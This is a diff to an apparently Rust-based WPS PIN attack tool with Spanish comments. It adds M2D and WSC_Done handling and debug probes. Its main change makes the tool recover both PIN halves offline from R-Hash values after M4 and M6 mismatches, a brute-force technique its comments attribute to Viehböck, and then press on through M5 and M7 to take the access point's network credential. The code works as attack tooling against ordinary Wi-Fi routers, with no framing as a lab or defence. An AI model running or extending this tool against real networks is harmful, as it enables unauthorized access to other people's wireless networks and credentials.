@@ -454,6 +454,7 @@ fn parse_eapol_eap(f: &[u8], fc: u16) -> Option<(u8, u8, u8, usize)> {
     let mut hlen = 24usize;
     if (fc & 0x0300) == 0x0300 { hlen += 6; } // ToDS+FromDS: addr4
     if sub >= 8 { hlen += 2; } // QoS
+    if (fc & 0x8000) != 0 { hlen += 4; } // Order: HT Control
     if f.len() < hlen + 12 { return None; }
     if f[hlen..hlen + 8] != [0xaa, 0xaa, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8e] { return None; }
     // EAPOL type debe ser EAP-Packet (0). Ignora Key(3)/Start(1)/Logoff(2).
@@ -1597,6 +1598,8 @@ struct WpsAttemptReport {
     cfg_error: Option<u16>,
     eap_fail: bool,
     eap_success: bool,
+    /// El AP respondio M2D y se le contesto con WSC_ACK (no prueba el PIN).
+    m2d: bool,
     data_ap: u32,
     assoc_status: Option<u16>,
     first_half_rejected: Option<u16>,
@@ -1636,7 +1639,11 @@ impl WpsAttemptReport {
             if !self.m1 {
                 "sin M1 (timeout esperando Identity/ventana EAP)".to_string()
             } else if !self.m2 {
-                "sin M2 del AP".to_string()
+                if self.m2d {
+                    "M2D del AP contestado con WSC_ACK; sin M2".to_string()
+                } else {
+                    "sin M2 del AP".to_string()
+                }
             } else if !self.m3 {
                 "sin M3 (cripto/atributos)".to_string()
             } else if !self.m4 {
@@ -1760,6 +1767,8 @@ fn wps_pin_attempt(
     let mut eap_counter: u8 = 1;
     // Reensamblado de fragmentos EAP-WSC del AP (flags MF/LF).
     let mut frag: Option<(u8, Vec<u8>)> = None;
+    // Diagnóstico: data frames del AP que no se parsean como EAPOL/EAP.
+    let mut dbg_data_ap = 0u32;
     // Sesión enrollee nueva por PIN (nonce/UUID nuevos; privk DH reutilizada).
     let mut nonce_e = [0u8; 16];
     rng.fill_bytes(&mut nonce_e);
@@ -1874,6 +1883,15 @@ fn wps_pin_attempt(
             }
             if rf.a2 == bssid {
                 rep.data_ap += 1;
+                if parse_eapol_eap(f, rf.fc).is_none() && dbg_data_ap < 8 {
+                    dbg_data_ap += 1;
+                    let pat = [0xaa, 0xaa, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8e];
+                    let snap_at = f.windows(8).position(|w| w == pat);
+                    let head: String = f.iter().take(48).map(|b| format!("{b:02x}")).collect();
+                    let prot = if f.len() >= 2 && (u16::from_le_bytes([f[0], f[1]]) & 0x4000) != 0 { 1 } else { 0 };
+                    println!("AIC_WPS_PROBE data_ap fc=0x{:04x} len={} prot={} snap_at={:?} head={}",
+                        rf.fc, f.len(), prot, snap_at, head);
+                }
             }
             let Some((code, eid, etype, boff)) = parse_eapol_eap(f, rf.fc) else { continue };
             if rf.a2 != bssid {
@@ -1997,8 +2015,17 @@ fn wps_pin_attempt(
                 continue;
             }
             if opcode == 0x02 || opcode == 0x05 {
-                println!("AIC_WPS_PROBE wsc opcode=0x{opcode:02x} flags=0x{eflags:02x} len={}", payload.len());
-                if opcode == 0x02 { rep.eap_success = true; }
+                // Opcodes de control WSC (hostap wps.h): 0x02=WSC_ACK (msg_type
+                // 0x0d), 0x05=WSC_Done (msg_type 0x0f). NO son EAP-Success (ese
+                // es EAP code=3, tratado arriba). Se validan/loguean sin marcar
+                // exito de EAP.
+                let ctl_tlvs = wps_parse_tlvs(payload);
+                let cmtype = wps_attr_get(&ctl_tlvs, 0x1022).and_then(|v| v.first().copied()).unwrap_or(0);
+                let en_ok = wps_attr_get(&ctl_tlvs, 0x101a).map(|v| v == nonce_e.as_slice()).unwrap_or(false);
+                let rn_ok = wps_attr_get(&ctl_tlvs, 0x1039).map(|v| v.len() == 16).unwrap_or(false);
+                let mt_ok = (opcode == 0x02 && cmtype == MSG_WSC_ACK)
+                    || (opcode == 0x05 && cmtype == MSG_WSC_DONE);
+                println!("AIC_WPS_PROBE wsc_control opcode=0x{opcode:02x} msg_type=0x{cmtype:02x} flags=0x{eflags:02x} len={} msg_type_ok={} enrollee_nonce_ok={} registrar_nonce_len_ok={}", payload.len(), mt_ok, en_ok, rn_ok);
                 continue;
             }
             if opcode != 0x03 && opcode != 0x04 {
@@ -2007,7 +2034,7 @@ fn wps_pin_attempt(
             }
             let tlvs = wps_parse_tlvs(payload);
             let mtype_dbg = wps_attr_get(&tlvs, 0x1022).and_then(|v| v.first().copied()).unwrap_or(0);
-            for (tag, val) in tlvs.iter().take(18) {
+            for (tag, val) in tlvs.iter().take(24) {
                 let vpreview = match *tag {
                     0x1022 | 0x104a | 0x1009 | 0x1012 | 0x1002 => format!(" val=0x{}", val.iter().map(|b| format!("{b:02x}")).collect::<String>()),
                     _ => String::new(),
@@ -2038,14 +2065,34 @@ fn wps_pin_attempt(
             }
             let mtype = wps_attr_get(&tlvs, 0x1022).and_then(|v| v.first().copied()).unwrap_or(0);
             if mtype == MSG_M2D {
-                let c = wps_attr_get(&tlvs, 0x1009)
-                    .filter(|e| e.len() >= 2)
-                    .map(|e| u16::from_be_bytes([e[0], e[1]]));
-                rep.cfg_error = c;
-                println!("AIC_WPS_PROBE m2d cfg_error={:?} (registrador no listo / credencial no disponible)", c);
-                rep.inconclusive = Some(format!("M2D config_error={:?}", c));
-                // M2D no prueba el PIN: se reporta inconcluso y se para este intento.
-                return rep;
+                // M2D = el registrador no tiene Device Password para este
+                // enrollee. NO prueba el PIN ni termina la sesion: hostap
+                // contesta WSC_ACK (con los nonces del M2D) y vuelve a esperar
+                // M2/M2D (wps_enrollee_get_msg case RECEIVED_M2D).
+                match parse_m2d(payload) {
+                    Ok(info) => {
+                        if info.enrollee_nonce != nonce_e {
+                            rep.inconclusive = Some("M2D con enrollee nonce ajeno".to_string());
+                            println!("AIC_WPS_PROBE m2d_error=enrollee_nonce_mismatch");
+                            return rep;
+                        }
+                        rep.m2d = true;
+                        let ack = wps_build_wsc_ack(&info.enrollee_nonce, &info.registrar_nonce);
+                        let eap_ack = build_eap_wfa(2, eid, 0x02, &ack);
+                        let frame_ack = build_aic_eap_frame(bssid, sta, &eap_ack);
+                        let tx_ack = send11w(&frame_ack);
+                        println!(
+                            "AIC_WPS_PROBE m2d cfg_error={} enrollee_nonce_ok=true wsc_ack_sent len={} tx={}",
+                            info.config_error, ack.len(), tx_ack
+                        );
+                    }
+                    Err(e) => {
+                        rep.inconclusive = Some(format!("M2D invalido: {e}"));
+                        println!("AIC_WPS_PROBE m2d_error={e}");
+                        return rep;
+                    }
+                }
+                continue;
             }
             if mtype == MSG_M2 {
                 rep.m2 = true;
@@ -2119,10 +2166,38 @@ fn wps_pin_attempt(
                         break;
                     }
                     Err(WpsError::FirstHalfMismatch) => {
-                        rep.cfg_error = Some(CFG_DEV_PWD_AUTH_FAILURE);
-                        rep.first_half_rejected = Some(CFG_DEV_PWD_AUTH_FAILURE);
-                        println!("AIC_WPS_PROBE m4 primera_mitad_no_coincide");
-                        break;
+                        // Ataque offline (Viehböck): quien conoce el PIN es el
+                        // AP; R-Hash1 permite probar 10.000 mitades sin
+                        // volver a hablarle. Si sale, seguimos con M5.
+                        println!("AIC_WPS_PROBE m4 primera_mitad_no_coincide; recuperando offline");
+                        match wps_session.brute_first_half(payload, &m3_bytes) {
+                            Ok(p1) => {
+                                println!("AIC_WPS_PROBE m4 p1_recuperada={p1:04} (offline)");
+                                let mut iv5 = [0u8; 16];
+                                rng.fill_bytes(&mut iv5);
+                                match wps_session.build_m5(payload, &iv5) {
+                                    Ok(m5) => {
+                                        m5_bytes = m5.clone();
+                                        let eap = build_eap_wfa(2, eid, 0x04, &m5);
+                                        let frame = build_aic_eap_frame(bssid, sta, &eap);
+                                        let _ = send11(&frame);
+                                        rep.m5 = true;
+                                        println!("AIC_WPS_PROBE m5_sent len={}", m5.len());
+                                    }
+                                    Err(e) => {
+                                        rep.inconclusive = Some(format!("m5: {e}"));
+                                        println!("AIC_WPS_PROBE m5_error={e}");
+                                        break;
+                                    }
+                                }
+                            }
+                            Err(e) => {
+                                rep.cfg_error = Some(CFG_DEV_PWD_AUTH_FAILURE);
+                                rep.first_half_rejected = Some(CFG_DEV_PWD_AUTH_FAILURE);
+                                println!("AIC_WPS_PROBE m4 sin recuperacion offline: {e}");
+                                break;
+                            }
+                        }
                     }
                     Err(e) => {
                         rep.inconclusive = Some(format!("m4: {e}"));
@@ -2154,10 +2229,36 @@ fn wps_pin_attempt(
                         }
                     }
                     Err(WpsError::SecondHalfMismatch) => {
-                        rep.cfg_error = Some(CFG_DEV_PWD_AUTH_FAILURE);
-                        rep.second_half_rejected = Some(CFG_DEV_PWD_AUTH_FAILURE);
-                        println!("AIC_WPS_PROBE m6 segunda_mitad_rechazada cfg_error={:?}", rep.cfg_error);
-                        break;
+                        // Igual que en M4: recuperar P2 offline desde R-Hash2.
+                        println!("AIC_WPS_PROBE m6 segunda_mitad_no_coincide; recuperando offline");
+                        match wps_session.brute_second_half(payload, &m5_bytes) {
+                            Ok(p2) => {
+                                println!("AIC_WPS_PROBE m6 p2_recuperada={} (offline)", String::from_utf8_lossy(&p2));
+                                let mut iv7 = [0u8; 16];
+                                rng.fill_bytes(&mut iv7);
+                                match wps_session.build_m7(payload, &iv7) {
+                                    Ok(m7) => {
+                                        m7_bytes = m7.clone();
+                                        let eap = build_eap_wfa(2, eid, 0x04, &m7);
+                                        let frame = build_aic_eap_frame(bssid, sta, &eap);
+                                        let _ = send11(&frame);
+                                        rep.m7 = true;
+                                        println!("AIC_WPS_PROBE m7_sent len={}", m7.len());
+                                    }
+                                    Err(e) => {
+                                        rep.inconclusive = Some(format!("m7: {e}"));
+                                        println!("AIC_WPS_PROBE m7_error={e}");
+                                        break;
+                                    }
+                                }
+                            }
+                            Err(e) => {
+                                rep.cfg_error = Some(CFG_DEV_PWD_AUTH_FAILURE);
+                                rep.second_half_rejected = Some(CFG_DEV_PWD_AUTH_FAILURE);
+                                println!("AIC_WPS_PROBE m6 sin recuperacion offline: {e}");
+                                break;
+                            }
+                        }
                     }
                     Err(WpsError::Config(c)) => {
                         rep.cfg_error = Some(c);
@@ -2197,6 +2298,13 @@ fn wps_pin_attempt(
                             cred.encr_type
                         );
                         rep.cred = Some(cred);
+                        // Tras M8 el enrollee envia WSC_Done (opcode 0x05,
+                        // msg_type 0x0f) para cerrar la negociacion WPS.
+                        let wsc_done = wps_build_wsc_done(&nonce_e, &wps_session.nonce_r);
+                        let eap_done = build_eap_wfa(2, eid, 0x05, &wsc_done);
+                        let frame_done = build_aic_eap_frame(bssid, sta, &eap_done);
+                        let tx_done = send11w(&frame_done);
+                        println!("AIC_WPS_PROBE wsc_done_sent len={} tx={}", wsc_done.len(), tx_done);
                         break;
                     }
                     Err(WpsError::Config(c)) => {
@@ -3923,7 +4031,7 @@ fn main() {
             println!("AIC_WPS_PIN={}", p);
         }
         println!(
-            "AIC_WPS_PROBE_RESULT assoc={:?} identity={} m1={} m2={} pubr_len={} m3={} m4={} cfg_error={:?} eap_fail={} data_ap={} m5={} m6={} m7={} m8={} cred={} eap_success={} attempts={} loop={} pin={} pin_ok={}",
+            "AIC_WPS_PROBE_RESULT assoc={:?} identity={} m1={} m2={} pubr_len={} m3={} m4={} cfg_error={:?} eap_fail={} data_ap={} m5={} m6={} m7={} m8={} cred={} eap_success={} attempts={} loop={} pin={} pin_ok={} m2d={}",
             assoc_status,
             rep.identity,
             rep.m1,
@@ -3943,7 +4051,8 @@ fn main() {
             attempts,
             loop_token,
             if let Some(p) = &single_pin { wps_mask(p) } else { "auto".to_string() },
-            pin_ok.as_deref().unwrap_or("none")
+            pin_ok.as_deref().unwrap_or("none"),
+            rep.m2d
         );
         if let Some(reason) = stop_reason {
             println!(
@@ -6139,6 +6248,23 @@ mod tests {
         let pin = *b"12345670";
         let rep = WpsAttemptReport { m4: true, m6: true, pin: Some(pin), ..Default::default() };
         assert_eq!(rep.outcome(), PinAttemptOutcome::PinConfirmed(pin));
+    }
+
+    #[test]
+    fn m2d_only_is_inconclusive_and_not_eap_success() {
+        let rep = WpsAttemptReport {
+            identity: true,
+            m1: true,
+            m2d: true,
+            ..Default::default()
+        };
+        assert!(!rep.eap_success);
+        let outcome = rep.outcome();
+        assert!(
+            matches!(&outcome, PinAttemptOutcome::Inconclusive(r) if r.contains("M2D") && r.contains("sin M2")),
+            "outcome inesperado: {:?}",
+            outcome
+        );
     }
 
     #[test]
